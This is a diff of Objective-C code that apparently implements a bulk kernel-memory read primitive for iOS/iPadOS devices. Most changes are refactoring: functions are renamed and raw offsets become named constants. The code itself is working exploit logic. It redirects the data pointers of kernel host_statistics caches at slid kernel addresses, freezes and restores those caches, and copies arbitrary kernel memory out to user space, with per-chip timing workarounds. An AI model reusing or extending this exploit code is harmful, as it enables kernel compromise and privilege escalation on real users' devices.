@@ -8,11 +8,14 @@
 
 static const uint64_t kBulkPageSize = 0x4000ULL;
 static const NSUInteger kBulkPrimeCalls = 16;
+static const uint64_t kCacheCurrentOffset = 0x8ULL;
+static const uint64_t kCacheDataOffset = 0x18ULL;
+static const uint64_t kFrozenCacheEnd = 0x100ULL;
 enum { kBulkFlavor = 3, kBulkCount = 4, kBulkAckFlavor = 5, kBulkAckCount = 12 };
 
 _Static_assert(HOST_VM_INFO64_COUNT == 0x68, "24B156 HOST_VM_INFO64 count changed");
 
-static uint64_t BulkElapsedMilliseconds(uint64_t startTicks) {
+static uint64_t elapsed_milliseconds(uint64_t startTicks) {
     if (!startTicks) return 0;
     static mach_timebase_info_data_t timebase;
     static dispatch_once_t onceToken;
@@ -28,7 +31,7 @@ static uint64_t BulkElapsedMilliseconds(uint64_t startTicks) {
 // model creation can damage the app heap while the trigger is active, so an
 // NSData creation at this point can abort the process. The caller owns `out`,
 // which holds exactly `expectedCount` 32-bit words for one kernel copyout.
-static kern_return_t BulkHostStatisticsFill(host_flavor_t flavor, mach_msg_type_number_t expectedCount, NSUInteger calls, uint32_t* out, mach_msg_type_number_t* lastCount) {
+static kern_return_t copy_host_statistics(host_flavor_t flavor, mach_msg_type_number_t expectedCount, NSUInteger calls, uint32_t* out, mach_msg_type_number_t* lastCount) {
     if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) {
         return KERN_FAILURE;
     }
@@ -45,11 +48,11 @@ static kern_return_t BulkHostStatisticsFill(host_flavor_t flavor, mach_msg_type_
     return result;
 }
 
-static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_number_t expectedCount, NSUInteger calls) {
+static NSData* host_statistics_snapshot(host_flavor_t flavor, mach_msg_type_number_t expectedCount, NSUInteger calls) {
     if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) return nil;
     uint32_t words[HOST_VM_INFO64_COUNT] = {0};
     mach_msg_type_number_t count = 0;
-    kern_return_t result = BulkHostStatisticsFill(flavor, expectedCount, calls, words, &count);
+    kern_return_t result = copy_host_statistics(flavor, expectedCount, calls, words, &count);
     if (result != KERN_SUCCESS || count != expectedCount) return nil;
     return [NSData dataWithBytes:words length:(NSUInteger)expectedCount * sizeof(uint32_t)];
 }
@@ -84,14 +87,14 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     const size_t ackWindowSize = (size_t)kBulkAckCount * sizeof(uint32_t);
     if (windowSize != 16 || ackWindowSize < sizeof(uint64_t) || ackWindowSize > kBulkPageSize || __builtin_add_overflow(_layout.bulkReadControlBase, self.slide, &control) ||
         __builtin_add_overflow(_layout.bulkReadDataBase, self.slide, &originalData) || __builtin_add_overflow(_layout.bulkReadAckControlBase, self.slide, &ackControl) ||
-        __builtin_add_overflow(_layout.bulkReadAckDataBase, self.slide, &ackOriginalData) || __builtin_add_overflow(control, 0x18ULL, &primaryPointerField)) {
+        __builtin_add_overflow(_layout.bulkReadAckDataBase, self.slide, &ackOriginalData) || __builtin_add_overflow(control, kCacheDataOffset, &primaryPointerField)) {
         return [self fail:@"bulk cache address invariant failed" code:84 error:error];
     }
-    NSData* prime = BulkHostStatisticsCacheCopy(kBulkFlavor, kBulkCount, kBulkPrimeCalls);
+    NSData* prime = host_statistics_snapshot(kBulkFlavor, kBulkCount, kBulkPrimeCalls);
     if (!prime || prime.length != windowSize) {
         return [self fail:@"bulk primary-cache prime failed" code:84 error:error];
     }
-    NSData* ackPrime = BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, kBulkPrimeCalls);
+    NSData* ackPrime = host_statistics_snapshot(kBulkAckFlavor, kBulkAckCount, kBulkPrimeCalls);
     if (!ackPrime || ackPrime.length != ackWindowSize) {
         return [self fail:@"bulk acknowledgement-cache prime failed" code:84 error:error];
     }
@@ -103,16 +106,13 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     _bulk.control = control;
     _bulk.originalData = originalData;
     _bulk.currentData = originalData;
-    _bulk.pointerUncertain = NO;
     _bulk.ackControl = ackControl;
     _bulk.ackOriginalData = ackOriginalData;
     _bulk.ackCurrentData = ackOriginalData;
-    _bulk.ackPointerUncertain = NO;
-    _bulk.ackReady = NO;
     NSError* ackError = nil;
     BOOL freezeAckLast = [self write64MaxAtAddress:ackControl value:UINT64_MAX error:&ackError];
-    BOOL freezeAckCurrent = freezeAckLast && [self write64MaxAtAddress:ackControl + 8 value:0x100 error:&ackError];
-    NSData* ackFrozen = freezeAckCurrent ? BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, 1) : nil;
+    BOOL freezeAckCurrent = freezeAckLast && [self write64MaxAtAddress:ackControl + kCacheCurrentOffset value:kFrozenCacheEnd error:&ackError];
+    NSData* ackFrozen = freezeAckCurrent ? host_statistics_snapshot(kBulkAckFlavor, kBulkAckCount, 1) : nil;
     if (!ackFrozen || ackFrozen.length != ackWindowSize) {
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk acknowledgement-cache freeze failed" code:84 error:error];
@@ -125,11 +125,11 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         // H12's carrier returns only after both stores are visible, so its
         // successful zero load can be released as soon as the cache confirms
         // the final pointer.
-        redirected = [self composedWrite64AtAddress:ackControl + 0x18 value:primaryPointerField zeroLoadResult:&ackZeroResult maxLoadResult:&ackMaxResult error:&ackError];
+        redirected = [self composedWrite64AtAddress:ackControl + kCacheDataOffset value:primaryPointerField zeroLoadResult:&ackZeroResult maxLoadResult:&ackMaxResult error:&ackError];
     } else {
         // H18 must retain its bounded settle here: this cache cannot safely
         // observe its own temporarily zero pointer. iPad uses direct exact.
-        redirected = [self write64ExactAtAddress:ackControl + 0x18 value:primaryPointerField error:&ackError];
+        redirected = [self write64ExactAtAddress:ackControl + kCacheDataOffset value:primaryPointerField error:&ackError];
     }
     uint64_t observedPointer = 0;
     if (redirected) {
@@ -146,12 +146,12 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     _bulk.ackReady = YES;
     NSError* freezeError = nil;
     BOOL freezeLast = [self write64MaxAtAddress:control value:UINT64_MAX error:&freezeError];
-    BOOL freezeCurrent = freezeLast && [self write64MaxAtAddress:control + 8 value:0x100 error:&freezeError];
+    BOOL freezeCurrent = freezeLast && [self write64MaxAtAddress:control + kCacheCurrentOffset value:kFrozenCacheEnd error:&freezeError];
     if (!freezeCurrent) {
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk primary-cache freeze failed" code:84 error:error];
     }
-    NSData* frozen = BulkHostStatisticsCacheCopy(kBulkFlavor, kBulkCount, 1);
+    NSData* frozen = host_statistics_snapshot(kBulkFlavor, kBulkCount, 1);
     if (!frozen || frozen.length != windowSize) {
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk primary-cache verification failed" code:84 error:error];
@@ -165,7 +165,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     if (!_bulk.active || _bulk.ackControl == 0 || kBulkAckFlavor == 0 || kBulkAckCount == 0) {
         return [self fail:@"bulk acknowledgement requested without a cache" code:85 error:error];
     }
-    NSData* snapshot = BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, 1);
+    NSData* snapshot = host_statistics_snapshot(kBulkAckFlavor, kBulkAckCount, 1);
     if (!snapshot || snapshot.length < sizeof(uint64_t)) {
         return [self fail:@"bulk acknowledgement copy failed" code:85 error:error];
     }
@@ -178,7 +178,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value error:(NSError**)error {
     uint64_t start = mach_absolute_time();
     uint64_t observed = 0;
-    while (BulkElapsedMilliseconds(start) <= 1500) {
+    while (elapsed_milliseconds(start) <= 1500) {
         NSError* pollError = nil;
         if (![self copyBulkReadAcknowledgedPointer:&observed error:&pollError]) {
             return [self fail:[NSString stringWithFormat:@"bulk pointer acknowledgement failed: %@", pollError.localizedDescription ?: @"unknown"] code:85 error:error];
@@ -186,7 +186,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         if (observed == value) return YES;
         usleep(1000);
     }
-    return [self fail:[NSString stringWithFormat:@"bulk pointer acknowledgement timed out wanted=%@ observed=%@", KRWHex64(value), KRWHex64(observed)] code:85 error:error];
+    return [self fail:[NSString stringWithFormat:@"bulk pointer acknowledgement timed out wanted=%@ observed=%@", krw_hex(value), krw_hex(observed)] code:85 error:error];
 }
 
 - (void)releaseObservedLoadResult:(KRWModelLoadResult*)result {
@@ -211,13 +211,13 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     KRWModelLoadResult* zeroResult = nil;
     KRWModelLoadResult* maxResult = nil;
     if (monotonic) {
-        issued = [self write64MaxAtAddress:_bulk.control + 0x18 value:value loadResult:&maxResult error:error];
+        issued = [self write64MaxAtAddress:_bulk.control + kCacheDataOffset value:value loadResult:&maxResult error:error];
     } else if (_target.transientZeroWrite) {
         // The acknowledgement cache treats the pointer field as data, so it
         // safely observes the zero+max pair without dereferencing the zero.
-        issued = [self composedWrite64AtAddress:_bulk.control + 0x18 value:value zeroLoadResult:&zeroResult maxLoadResult:&maxResult error:error];
+        issued = [self composedWrite64AtAddress:_bulk.control + kCacheDataOffset value:value zeroLoadResult:&zeroResult maxLoadResult:&maxResult error:error];
     } else {
-        issued = [self write64ExactAtAddress:_bulk.control + 0x18 value:value error:error];
+        issued = [self write64ExactAtAddress:_bulk.control + kCacheDataOffset value:value error:error];
     }
     if (!issued) return NO;
     if (![self waitForBulkReadDataPointer:value error:error]) {
@@ -235,11 +235,11 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         return [self fail:@"bulk read requested without an open session" code:85 error:error];
     }
     if (size == 0) return YES;
-    if (!output || !KRWIsCanonicalKernelAddress(address)) {
+    if (!output || !krw_is_kernel_address(address)) {
         return [self fail:@"bulk read received an invalid kernel range" code:85 error:error];
     }
     uint64_t requestedEnd = 0;
-    if (__builtin_add_overflow(address, (uint64_t)size - 1, &requestedEnd) || !KRWIsCanonicalKernelAddress(requestedEnd)) {
+    if (__builtin_add_overflow(address, (uint64_t)size - 1, &requestedEnd) || !krw_is_kernel_address(requestedEnd)) {
         return [self fail:@"bulk read kernel range overflow" code:85 error:error];
     }
     uint8_t* destination = output;
@@ -263,9 +263,9 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         }
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
-        kern_return_t hostReturn = BulkHostStatisticsFill(kBulkFlavor, kBulkCount, 1, words, &hostCount);
+        kern_return_t hostReturn = copy_host_statistics(kBulkFlavor, kBulkCount, 1, words, &hostCount);
         if (hostReturn != KERN_SUCCESS || hostCount != kBulkCount) {
-            return [self fail:[NSString stringWithFormat:@"bulk copyout %@ failed kr=0x%x count=%u", KRWHex64(windowStart), hostReturn, hostCount] code:85 error:error];
+            return [self fail:[NSString stringWithFormat:@"bulk copyout %@ failed kr=0x%x count=%u", krw_hex(windowStart), hostReturn, hostCount] code:85 error:error];
         }
         memcpy(destination, (const uint8_t*)words + sourceOffset, amount);
         destination += amount;
@@ -288,9 +288,9 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         NSError* directError = nil;
         BOOL directRestore = NO;
         if (_target.transientZeroWrite && _target.zeroMapCount == 1) {
-            directRestore = [self composedWrite64AtAddress:_bulk.control + 0x18 value:_bulk.originalData error:&directError];
+            directRestore = [self composedWrite64AtAddress:_bulk.control + kCacheDataOffset value:_bulk.originalData error:&directError];
         } else {
-            directRestore = [self write64MaxAtAddress:_bulk.control + 0x18 value:_bulk.originalData error:&directError];
+            directRestore = [self write64MaxAtAddress:_bulk.control + kCacheDataOffset value:_bulk.originalData error:&directError];
         }
         _bulk.active = NO;
         _bulk.ackReady = NO;
@@ -325,16 +325,20 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         const BOOL monotonic = !_bulk.ackPointerUncertain && _bulk.ackOriginalData > _bulk.ackCurrentData;
         _bulk.ackPointerUncertain = YES;
         if (monotonic) {
-            ackRestored = [self write64MaxAtAddress:_bulk.ackControl + 0x18 value:_bulk.ackOriginalData loadResult:&ackRestoreMax error:&restoreError];
+            ackRestored = [self write64MaxAtAddress:_bulk.ackControl + kCacheDataOffset value:_bulk.ackOriginalData loadResult:&ackRestoreMax error:&restoreError];
             if (ackRestored && _target.zeroMapCount == 2) {
                 // This cache cannot acknowledge its own pointer. Only H18's
                 // asynchronous carrier needs the measured visibility bound.
                 usleep(1200 * 1000);
             }
         } else if (_target.transientZeroWrite && _target.zeroMapCount == 1) {
-            ackRestored = [self composedWrite64AtAddress:_bulk.ackControl + 0x18 value:_bulk.ackOriginalData zeroLoadResult:&ackRestoreZero maxLoadResult:&ackRestoreMax error:&restoreError];
+            ackRestored = [self composedWrite64AtAddress:_bulk.ackControl + kCacheDataOffset
+                                                   value:_bulk.ackOriginalData
+                                          zeroLoadResult:&ackRestoreZero
+                                           maxLoadResult:&ackRestoreMax
+                                                   error:&restoreError];
         } else {
-            ackRestored = [self write64ExactAtAddress:_bulk.ackControl + 0x18 value:_bulk.ackOriginalData error:&restoreError];
+            ackRestored = [self write64ExactAtAddress:_bulk.ackControl + kCacheDataOffset value:_bulk.ackOriginalData error:&restoreError];
         }
         if (ackRestored) {
             _bulk.ackCurrentData = _bulk.ackOriginalData;
@@ -346,10 +350,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     if (!ackRestored) {
         return [self fail:[NSString stringWithFormat:@"bulk acknowledgement-pointer restore failed: %@", restoreError.localizedDescription ?: @"unknown"] code:86 error:error];
     }
-    if (![self rearmBulkControl:_bulk.ackControl flavor:kBulkAckFlavor count:kBulkAckCount error:error] || ![self rearmBulkControl:_bulk.control
-                                                                                                                                                  flavor:kBulkFlavor
-                                                                                                                                                   count:kBulkCount
-                                                                                                                                                   error:error])
+    if (![self rearmBulkControl:_bulk.ackControl flavor:kBulkAckFlavor count:kBulkAckCount error:error] || ![self rearmBulkControl:_bulk.control flavor:kBulkFlavor count:kBulkCount error:error])
         return NO;
     memset(&_bulk, 0, sizeof(_bulk));
     return YES;
@@ -358,12 +359,12 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
 - (BOOL)rearmBulkControl:(uint64_t)control flavor:(host_flavor_t)flavor count:(mach_msg_type_number_t)count error:(NSError**)error {
     KRWModelLoadResult* current = nil;
     KRWModelLoadResult* last = nil;
-    BOOL reset = [self zero64AtAddress:control + 8 loadResult:&current error:error] && [self zero64AtAddress:control loadResult:&last error:error];
+    BOOL reset = [self zero64AtAddress:control + kCacheCurrentOffset loadResult:&current error:error] && [self zero64AtAddress:control loadResult:&last error:error];
     if (!reset) {
         [self releaseObservedLoadResult:current];
         return NO;
     }
-    NSData* snapshot = BulkHostStatisticsCacheCopy(flavor, count, 1);
+    NSData* snapshot = host_statistics_snapshot(flavor, count, 1);
     [self releaseObservedLoadResult:current];
     [self releaseObservedLoadResult:last];
     return snapshot && snapshot.length == (size_t)count * sizeof(uint32_t) ? YES : [self fail:@"bulk cache rearm failed" code:86 error:error];
